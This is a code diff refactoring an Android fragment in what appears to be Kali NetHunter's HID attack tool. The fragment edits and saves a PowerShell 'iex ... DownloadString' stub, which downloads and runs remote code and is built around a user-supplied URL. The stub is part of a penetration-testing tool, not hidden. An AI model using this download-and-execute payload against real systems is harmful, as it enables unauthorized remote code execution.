@@ -5,79 +5,100 @@ import android.content.SharedPreferences;
 import android.os.Bundle;
 import android.view.LayoutInflater;
 import android.view.View;
-import android.view.View.OnClickListener;
 import android.view.ViewGroup;
-import android.widget.Button;
-import android.widget.EditText;
-import android.widget.TextView;
 
+import com.offsec.nethunter.command.CommandResult;
+import com.offsec.nethunter.command.CommandState;
+import com.offsec.nethunter.command.RootCommand;
+import com.offsec.nethunter.databinding.HidPowershellHttpBinding;
 import com.offsec.nethunter.utils.NhPaths;
-import com.offsec.nethunter.utils.ShellExecuter;
 
 import java.util.regex.Matcher;
 import java.util.regex.Pattern;
 
+import androidx.annotation.NonNull;
 import androidx.annotation.Nullable;
+import androidx.fragment.app.Fragment;
+import androidx.lifecycle.LiveData;
 
-public class HidPowershellHttpFragment extends HidFragment implements OnClickListener {
-    private Context context;
+/**
+ * Powershell HTTP payload tab: edits the iex download stub served from the
+ * chroot web root. Saves run through RootCommand with per-tab save state.
+ */
+public class HidPowershellHttpFragment extends Fragment {
+    private HidPowershellHttpBinding binding;
     private String configFileUrlPath;
+    private LiveData<CommandState> saveRun;      // per-tab save state, from the runner
+    private boolean saveReported;                // the result line lands once, not per rotation
 
     @Override
     public void onCreate(@Nullable Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
-        context = getContext();
         configFileUrlPath = NhPaths.CHROOT_PATH() + "/var/www/html/powershell-url";
     }
 
+    @Nullable
     @Override
-    public View onCreateView(LayoutInflater inflater, ViewGroup container,
-                             Bundle savedInstanceState) {
-        View rootView = inflater.inflate(R.layout.hid_powershell_http, container, false);
-        TextView powershellDescription = rootView.findViewById(R.id.hid_powershell_desc);
-        SharedPreferences sharedpreferences = getActivity().getSharedPreferences(BuildConfig.APPLICATION_ID, Context.MODE_PRIVATE);
-        boolean iswatch = sharedpreferences.getBoolean("running_on_wearos", false);
-        if (iswatch) powershellDescription.setText("Powershell HTTP");
-        Button b = rootView.findViewById(R.id.powershellOptionsUpdate);
-        b.setOnClickListener(this);
-        loadOptions(rootView);
-        return rootView;
+    public View onCreateView(@NonNull LayoutInflater inflater, @Nullable ViewGroup container,
+                             @Nullable Bundle savedInstanceState) {
+        binding = HidPowershellHttpBinding.inflate(inflater, container, false);
+        SharedPreferences sharedpreferences = requireActivity().getSharedPreferences(
+                BuildConfig.APPLICATION_ID, Context.MODE_PRIVATE);
+        if (sharedpreferences.getBoolean("running_on_wearos", false)) {
+            // Round screens get the short title instead of the long description.
+            binding.hidPowershellDesc.setText(R.string.nh_hid_title_powershell_http);
+        }
+        binding.powershellOptionsUpdate.setOnClickListener(v -> savePayloadUrl());
+        // Skip the reload when recreating, so unsaved edits survive rotation.
+        if (savedInstanceState == null) loadOptions();
+        // A save started before rotation keeps driving the button from its LiveData.
+        if (saveRun != null) saveRun.observe(getViewLifecycleOwner(), this::onSaveState);
+        return binding.getRoot();
     }
 
-    public void onClick(View v) {
-        if (v.getId() == R.id.powershellOptionsUpdate) {
-            if (getView() == null) {
-                return;
-            }
-            ShellExecuter exe = new ShellExecuter();
-            EditText newPayloadUrl = getView().getRootView().findViewById(R.id.payloadUrl);
-            String newText = "iex (New-Object Net.WebClient).DownloadString(\"" + newPayloadUrl.getText() + "\"); ";
+    @Override
+    public void onDestroyView() {
+        binding = null;
+        super.onDestroyView();
+    }
 
-            boolean isSaved = exe.SaveFileContents(newText, configFileUrlPath);
-            if (!isSaved) {
-                NhPaths.showMessage(context, "Source not updated (configFileUrlPath)");
-            }
+    private void savePayloadUrl() {
+        if (binding == null) return;
+        // Real in-flight check from the runner's state, never a sticky boolean.
+        if (saveRun != null && !CommandState.finished(saveRun)) return;
+        saveReported = false;
+        String newText = "iex (New-Object Net.WebClient).DownloadString(\""
+                + binding.payloadUrl.getText() + "\"); ";
+        log(getString(R.string.nh_hid_saving));
+        saveRun = RootCommand.run("cat << 'NH_EOF' > " + configFileUrlPath, newText, "NH_EOF");
+        saveRun.observe(getViewLifecycleOwner(), this::onSaveState);
+    }
+
+    private void onSaveState(CommandState state) {
+        if (binding == null) return;
+        binding.powershellOptionsUpdate.setEnabled(!state.isRunning());
+        if (state.isRunning() || saveReported) return;
+        saveReported = true;
+        if (state instanceof CommandState.Succeeded) {
+            log(getString(R.string.nh_hid_source_saved, configFileUrlPath));
         } else {
-            NhPaths.showMessage(context, "Unknown click");
+            CommandResult result = state.result();
+            log(result != null ? result.describeFailure()
+                    : getString(R.string.nh_cmd_failed, -1));
         }
     }
 
-    private void loadOptions(final View rootView) {
-        final EditText payloadUrl = rootView.findViewById(R.id.payloadUrl);
-        final ShellExecuter exe = new ShellExecuter();
+    private void loadOptions() {
+        RootCommand.run("cat " + configFileUrlPath).observe(getViewLifecycleOwner(), state -> {
+            if (!(state instanceof CommandState.Succeeded) || binding == null) return;
+            Matcher url = Pattern.compile("DownloadString\\(\"(.*)\"\\)", Pattern.MULTILINE)
+                    .matcher(state.result().stdout);
+            if (url.find()) binding.payloadUrl.setText(url.group(1));
+        });
+    }
 
-        new Thread(() -> {
-            final String textUrl = exe.ReadFile_SYNC(configFileUrlPath);
-            String regExPatPayloadUrl = "DownloadString\\(\"(.*)\"\\)";
-            Pattern patternPayloadUrl = Pattern.compile(regExPatPayloadUrl, Pattern.MULTILINE);
-            final Matcher matcherPayloadUrl = patternPayloadUrl.matcher(textUrl);
-
-            payloadUrl.post(() -> {
-                if (matcherPayloadUrl.find()) {
-                    String payloadUrlValue = matcherPayloadUrl.group(1);
-                    payloadUrl.setText(payloadUrlValue);
-                }
-            });
-        }).start();
+    private void log(String line) {
+        Fragment parent = getParentFragment();
+        if (parent instanceof HidFragment) ((HidFragment) parent).logToConsole(line);
     }
 }
